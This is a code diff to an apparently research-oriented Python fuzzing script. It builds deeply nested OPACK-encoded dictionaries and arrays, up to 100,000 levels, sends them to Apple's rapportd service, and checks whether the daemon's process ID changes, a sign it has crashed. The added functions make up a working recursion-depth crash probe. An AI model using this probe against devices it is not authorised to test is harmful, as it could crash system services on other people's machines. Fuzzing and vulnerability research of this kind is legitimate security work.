@@ -114,15 +114,103 @@ def log_tail(seconds: int = 20) -> str:
     )
 
 
+def raw_nested_dict(depth: int, innermost: bytes) -> bytes:
+    """Build OPACK-encoded nested dict bytes directly, bypassing Python recursion.
+    Format per depth: 0xE1 (dict with 1 entry) 0x41 'n' <inner>
+    """
+    key_n = b"\x41n"  # string len 1 = 0x41, 'n'
+    # innermost wrapped in {"_pd": <tlv>}
+    # use iterative concatenation
+    buf = bytearray(innermost)
+    head = b"\xE1\x43_pd"  # never used here; we wrap inner differently below
+    # Actually: start with {"_pd": TLV8} bytes
+    inner = bytearray(b"\xE1\x43_pd")
+    # append data TLV for innermost (tlv is bytes)
+    # innermost is already valid TLV8 bytes; encode as OPACK data
+    n = len(innermost)
+    if n <= 0x20:
+        inner.append(0x70 + n)
+    elif n <= 0xFF:
+        inner.append(0x91); inner.append(n)
+    else:
+        raise ValueError("innermost too big for simple path")
+    inner.extend(innermost)
+    # Wrap N times in {"n": ...}
+    for _ in range(depth):
+        wrap = bytearray(b"\xE1\x41n")
+        wrap.extend(inner)
+        inner = wrap
+    return bytes(inner)
+
+
+def raw_nested_array(depth: int) -> bytes:
+    """OPACK array-of-array nested 'depth' times, innermost contains null."""
+    inner = bytearray(b"\x03")  # null
+    for _ in range(depth):
+        wrap = bytearray(b"\xD1")  # array with 1 entry
+        wrap.extend(inner)
+        inner = wrap
+    return bytes(inner)
+
+
 def test_recursion():
     print("\n=== OPACK recursion depth ===")
     pid0 = rapportd_pid()
-    for depth in [5, 10, 20, 50, 100, 200, 500, 1000, 5000]:
+    # Raw-bytes test: send ftype 0x05 with {"_pd": tlv8} deeply wrapped in
+    # {"n": ...} layers. The _pd is buried and likely NOT extracted by the
+    # server (which looks for top-level _pd), so we're specifically testing
+    # the OPACK DECODER'S behavior on nested objects.
+    tlv = valid_m1()
+    for depth in [10, 100, 1000, 5000, 10000, 50000, 100000]:
+        body = raw_nested_dict(depth, tlv)
+        try:
+            greet, reply, err = send_body(0x05, body, hold=0.7)
+        except Exception as e:
+            print(f"  raw_dict depth={depth:7d}: send err={e}")
+            continue
+        pid_now = rapportd_pid()
+        dead = "  *** PID CHANGED ***" if pid_now != pid0 else ""
+        head = reply[:12].hex() if reply else "none"
+        err_str = f" err={err}" if err else ""
+        print(f"  raw_dict depth={depth:7d}: bodylen={len(body):8d} reply={head}{err_str}{dead}")
+        if pid_now != pid0:
+            return
+        time.sleep(0.3)
+
+    print("--- raw nested arrays ---")
+    for depth in [10, 100, 1000, 5000, 10000, 50000]:
+        body_inner = raw_nested_array(depth)
+        # wrap in {"_pd": tlv8, "deep": nested_array}
+        # hand-encode: {"_pd": <tlv8 as data>, "deep": <nested_array raw>}
+        pd_key = b"\xE2\x43_pd"  # dict with 2 entries, then key
+        tlv = valid_m1()
+        # we'll encode: 0xE2 0x43 '_pd' <data tlv> 0x44 'deep' <raw>
+        key1 = b"\x43_pd"
+        key2 = b"\x44deep"
+        val1 = bytes([0x91, len(tlv)]) + tlv
+        body = b"\xE2" + key1 + val1 + key2 + body_inner
+        try:
+            greet, reply, err = send_body(0x05, body, hold=0.7)
+        except Exception as e:
+            print(f"  raw_arr depth={depth:7d}: send err={e}")
+            continue
+        pid_now = rapportd_pid()
+        dead = "  *** PID CHANGED ***" if pid_now != pid0 else ""
+        head = reply[:12].hex() if reply else "none"
+        err_str = f" err={err}" if err else ""
+        print(f"  raw_arr depth={depth:7d}: bodylen={len(body):8d} reply={head}{err_str}{dead}")
+        if pid_now != pid0:
+            return
+        time.sleep(0.3)
+
+    # keep old tests for comparison
+    print("--- python-encoder dict (hits python limit ~500) ---")
+    for depth in [5, 10, 20, 50, 100, 200]:
         try:
             d = build_nested_dict(depth)
             body = opack_enc(d)
         except RecursionError:
-            print(f"  dict depth={depth:5d}: python RecursionError during encode")
+            print(f"  py_dict depth={depth:5d}: python RecursionError during encode")
             continue
         try:
             greet, reply, err = send_body(0x05, body, hold=0.5)
